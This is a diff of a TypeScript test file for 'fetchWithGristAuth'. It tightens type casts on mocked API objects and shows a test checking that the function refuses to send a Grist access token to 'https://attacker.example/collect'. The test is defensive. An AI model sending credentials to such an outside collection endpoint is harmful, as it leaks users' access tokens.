@@ -23,7 +23,7 @@ describe("fetchWithGristAuth", () => {
         token: "test-token",
         baseUrl: "https://grist.example/o/docs/api/docs/doc1",
       }),
-    } satisfies Pick<GristDocApi, "getAccessToken"> as GristDocApi
+    } satisfies Pick<GristDocApi, "getAccessToken"> as unknown as GristDocApi
 
     const form = new FormData()
     form.append("upload", new Blob(["hi"]), "a.txt")
@@ -52,7 +52,7 @@ describe("fetchWithGristAuth", () => {
         token: "ro-token",
         baseUrl: "https://grist.example/o/docs/api/docs/doc1",
       }),
-    } satisfies Pick<GristDocApi, "getAccessToken"> as GristDocApi
+    } satisfies Pick<GristDocApi, "getAccessToken"> as unknown as GristDocApi
 
     await fetchWithGristAuth(docApi, "/tables/Foo/records", { readOnly: true })
 
@@ -69,7 +69,7 @@ describe("fetchWithGristAuth", () => {
         token: "secret-token",
         baseUrl: "https://grist.example/o/docs/api/docs/doc1",
       }),
-    } satisfies Pick<GristDocApi, "getAccessToken"> as GristDocApi
+    } satisfies Pick<GristDocApi, "getAccessToken"> as unknown as GristDocApi
 
     await expect(fetchWithGristAuth(docApi, "https://attacker.example/collect")).rejects.toThrow(
       /refusing to send the Grist access token to https:\/\/attacker\.example/
